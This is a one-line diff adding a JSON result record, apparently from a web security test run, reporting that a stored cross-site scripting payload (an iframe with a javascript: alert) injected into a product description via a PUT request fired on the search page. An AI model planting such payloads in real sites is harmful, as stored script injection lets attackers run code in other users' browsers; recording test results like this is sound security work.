@@ -1,0 +1,1 @@
+[{"target_id":"xss-product","param":"description","payload":"<iframe src=\"javascript:alert(`xss`)\">","executed":true,"evidence":"PUT /api/Products/1 returned 200; alert() fired on /#/search"}]
